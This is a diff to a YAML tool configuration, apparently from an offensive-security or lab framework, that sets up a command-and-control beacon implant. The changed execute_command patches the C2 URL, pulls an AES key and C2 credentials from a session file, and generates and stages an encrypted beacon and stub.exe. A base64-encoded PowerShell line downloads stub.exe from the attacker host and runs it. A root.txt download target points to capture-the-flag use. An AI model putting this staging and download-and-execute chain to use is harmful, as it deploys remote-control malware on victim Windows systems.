@@ -22,9 +22,16 @@ tool:
   repo_url: https://github.com/grisuno/beacon.git
   install_path: external/.exploit/beacon
   install_command: make windows
-  execute_command: git restore . ; git pull ; chmod +x *.sh && ./gen_beacon.sh &&
-    cp stub.exe ../../../sessions/stub.exe && cp beacon.enc ../../../sessions/beacon.enc
-    && cp implant_config_windows.json ../../../sessions/implant_config_windows.json
+  execute_command: git restore . ; git pull ; sed -i 's|#define C2_URL "http://$C2_HOST/beacon.enc"|#define
+    C2_URL "http://$C2_HOST:${STAGE_PORT:-80}/s/beacon.enc"|' gen_beacon.sh ; chmod
+    +x *.sh && AES_HEX=$(python3 -c "import json;print(json.load(open('../../../sessions/c2_lab.json')).get('aes_hex',''))")
+    && C2U=$(python3 -c "import json;print(json.load(open('../../../sessions/c2_lab.json')).get('user',''))")
+    && C2P=$(python3 -c "import json;print(json.load(open('../../../sessions/c2_lab.json')).get('password',''))")
+    && STAGE_PORT={http_port} ./gen_beacon.sh --c2-host {lhost} --c2-port {c2_port}
+    --url https://{lhost}:{c2_port} --maleable {c2_malleable_route} --aes-key $AES_HEX
+    --c2-user $C2U --c2-pass $C2P && cp stub.exe ../../../sessions/stub.exe && cp
+    beacon.enc ../../../sessions/beacon.enc && cp implant_config_windows.json ../../../sessions/implant_config_windows.json
+    && echo "[beacon] stub.exe + beacon.enc + config staged at sessions/"
   download_file: C:\Users\Administrator\Desktop\root.txt
   lazycommand: encodewinbase64 powershell -c 'Invoke-WebRequest "http://{lhost}/stub.exe"
     -OutFile "stub.exe"; Start-Process "stub.exe"'
